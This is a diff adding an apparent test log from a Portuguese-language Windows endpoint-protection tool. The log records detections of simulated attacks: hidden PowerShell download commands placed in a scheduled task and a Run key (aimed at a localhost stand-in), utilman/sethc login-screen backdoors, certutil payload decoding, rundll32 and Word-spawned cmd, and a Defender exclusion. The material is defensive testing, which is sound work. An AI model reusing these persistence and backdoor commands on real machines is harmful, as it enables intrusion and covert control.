@@ -1,0 +1,34 @@
+43
+44
+SUCCESS: The scheduled task "Pasta\TarefaMa" has successfully been created.
+45
+46
+utilman era 282624, agora 339968
+47
+48
+C:\
+C:\Users\Public
+D:\
+49
+50
+cmd 7476 suspensas 2/2
+rundll32 3768 suspensas 4/4
+winword 4760 suspensas 0/6
+2026-12-28T12:26:34.9216005+00:00 | R45 | Regra | Critico | Avisou |  | Gatilho novo e escondido no WMI: 'mdc'. Ele roda: cmd.exe /c echo teste Alguns programas de gestão usam isso; se ninguém da equipe conhece, trate como invasão. | alvo linha|wmi|mdc|da69ac5846f00dd3ba82938328c6cbdecc11147e64aff45049f6fb83c7fc870c
+2026-12-28T12:25:34.9362197+00:00 | R46 | Regra | Critico | Mandou repor o original |  | A tela de login foi adulterada: o utilman.exe é o cmd.exe com outro nome. Assim alguém abre um programa como SYSTEM sem digitar senha. Se este aviso voltar amanhã, o Windows não conseguiu repor o arquivo e precisa de reparo. O Windows está repondo o arquivo original. | alvo 
+2026-12-28T12:25:34.8878316+00:00 | R46 | Regra | Critico | Avisou |  | A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. | alvo 
+2026-12-28T12:25:34.8629492+00:00 | R46 | Regra | Critico | Desfez a troca |  | A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções. | alvo 
+2026-12-28T12:25:34.6083918+00:00 | R43 | Regra | Alerta | Retirou |  | Programa suspeito passou a iniciar com o Windows: 'Mau', que baixa um programa da internet. Comando: powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1" Onde: HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run. Foi retirado; para devolver, use Desfazer na aba Correções. | alvo linha|inicio|Mau|4552e02651457840c1ed87581797739bfc2a8facc124940c1c5737b057b55bc5
+2026-12-28T12:25:22.9595921+00:00 | R50 | Regra | Critico | Pausou o programa | runnervm8z2it\runneradmin | O winword abriu o cmd.exe, jeito comum de um documento infectado agir (usuário runnervm8z2it\runneradmin). Comando: "cmd.exe" /c ping -n 40 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções. | alvo linha|winword.exe>cmd|ce07d2d9da6dde1d61db7ec39873516d5deadfb60b81535c770f86456b57c9df
+2026-12-28T12:25:20.3260580+00:00 | R49 | Regra | Alerta | Pausou o programa | runnervm8z2it\runneradmin | O rundll32.exe, um programa do Windows, abriu um arquivo de pasta temporária ou de usuário (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\rundll32.exe" C:\Users\Public\md\x.dll,Nada  O programa foi pausado; para liberar, use Desfazer na aba Correções. | alvo linha|powershell.exe>rundll32|5e33ad70ab4817e48544cb244c30833ccf743c676c73b1cc498a4730933865fe
+2026-12-28T12:25:20.0587055+00:00 | R49 | Regra | Alerta | Avisou | runnervm8z2it\runneradmin | O certutil.exe, um programa do Windows, transformou um texto em programa (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\certutil.exe" -decode C:\md\x.b64 C:\md\x.out | alvo linha|powershell.exe>certutil|70068b9ba23a4a3448b0b114530a31370fb141c254879b58a5ecc57a7a989d85
+2026-12-28T12:25:18.0492777+00:00 | R47 | Regra | Alerta | Só observou | runnervm8z2it\runneradmin | Programa de acesso remoto usado pela primeira vez nesta máquina: AnyDesk (usuário runnervm8z2it\runneradmin). Programa: C:\md\anydesk.exe. Se foi a sua equipe, não precisa fazer nada: este aviso não se repete. Regra em Observar: nada foi bloqueado. | alvo prog|c:\md\anydesk.exe|sha:bf95f9b882da56a39492bd60caba1481e74040791378a435c9fb8f711ef988a6
+2026-12-28T12:25:17.9696646+00:00 | R44 | Regra | Alerta | Retirou | runnervm8z2it\runneradmin | Tarefa agendada suspeita '\Pasta\TarefaMa', que baixa um programa da internet (usuário runnervm8z2it\runneradmin). Ela roda: powershell -w hidden -c iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\b.ps1 Foi retirado; para devolver, use Desfazer na aba Correções. | alvo linha|tarefa|\Pasta\TarefaMa|af1c40828cbcf2863af6ae260354151cbbe46a3ea99bb7e6c6b12b9908ace4cf
+2026-12-28T12:24:36.7304581+00:00 | R49 | Configuração | Info | Configuração |  | Regra 49 (Programa do Windows usado para rodar vírus) mudou de Observar para Ativado. | alvo 
+2026-12-28T12:24:36.7069200+00:00 | R44 | Configuração | Info | Configuração |  | Regra 44 (Tarefa agendada suspeita criada nesta máquina) mudou de Observar para Ativado. | alvo 
+2026-12-28T12:24:36.6924570+00:00 | R43 | Configuração | Info | Configuração |  | Regra 43 (Programa suspeito iniciando com o Windows) mudou de Observar para Ativado. | alvo 
+2026-12-28T12:22:42.6285573+00:00 | R51 | Teste | Info | Só registrou |  | Teste da regra 51 pelo painel: detectado. Nenhuma ação foi feita. | alvo 
+2026-12-28T12:22:42.5725577+00:00 | R19 | Teste | Info | Só registrou |  | Teste da regra 19 pelo painel: detectado. Nenhuma ação foi feita. | alvo 
+2026-12-28T12:22:34.1995997+00:00 | R48 | Regra | Critico | Avisou |  | Exclusão nova no antivírus Defender: pasta ou arquivo 'D:\'. O Defender deixa de olhar isso. | alvo exclusao|309f83c0120bad8913e63105f3fbcc7f7f90d1f6a8b59c74ecf685fadbb58426
+2026-12-28T12:21:35.9827467+00:00 | R48 | Regra | Info | Só registrou |  | Exclusões do Defender que já existiam nesta máquina: D:\. | alvo 
+Mau no Run: False Antigo: True Normal: True vbs: True tarefa: False Debugger: False utilman 339968
